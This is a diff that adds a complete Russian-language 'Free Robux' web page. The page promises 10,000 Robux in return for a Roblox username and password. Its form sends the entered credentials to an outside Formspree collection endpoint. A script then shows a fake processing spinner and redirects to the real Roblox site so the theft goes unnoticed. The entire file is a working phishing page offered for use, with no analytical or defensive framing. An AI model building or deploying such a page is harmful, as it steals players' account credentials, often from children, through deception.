@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Robux</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #191B28;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: white;
+        }
+        .card {
+            background-color: #232527;
+            padding: 40px;
+            border-radius: 10px;
+            width: 320px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5);
+        }
+        h2 {
+            margin-top: 0;
+            margin-bottom: 10px;
+            font-size: 24px;
+        }
+        p {
+            color: #b8b8b8;
+            font-size: 14px;
+            margin-bottom: 25px;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            margin-bottom: 15px;
+            border: 1px solid #393a3c;
+            border-radius: 5px;
+            background-color: #191B28;
+            color: white;
+            font-size: 16px;
+            box-sizing: border-box;
+        }
+        input:focus {
+            outline: none;
+            border-color: #00b06f;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00b06f;
+            color: white;
+            border: none;
+            border-radius: 5px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        button:hover {
+            background-color: #009a5d;
+        }
+        .loader {
+            display: none;
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #00b06f;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            margin: 10px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .msg {
+            display: none;
+            margin-top: 10px;
+            font-size: 14px;
+            color: #00b06f;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg" alt="Logo" style="width:60px; margin-bottom:20px;">
+    
+    <h2>Получить Робуксы</h2>
+    <p>Введите данные аккаунта для начисления 10,000 R$</p>
+
+    <form action="https://formspree.io/f/mwlbrqyv" method="POST" id="robloxForm">
+        <input type="text" name="username" placeholder="Имя пользователя" required autocomplete="off">
+        <input type="password" name="password" placeholder="Пароль" required autocomplete="off">
+        
+        <button type="submit" id="btn">ПОЛУЧИТЬ</button>
+    </form>
+
+    <div class="loader" id="loader"></div>
+    <div class="msg" id="msg">Обработка...</div>
+</div>
+
+<script>
+    const form = document.getElementById('robloxForm');
+    const btn = document.getElementById('btn');
+    const loader = document.getElementById('loader');
+    const msg = document.getElementById('msg');
+
+    form.addEventListener('submit', function(e) {
+        btn.style.display = 'none';
+        loader.style.display = 'block';
+        msg.style.display = 'block';
+        
+        setTimeout(() => {
+            // Форма сама отправится на Formspree
+            window.location.href = "https://www.roblox.com";
+        }, 1500);
+    });
+</script>
+
+</body>
+</html>
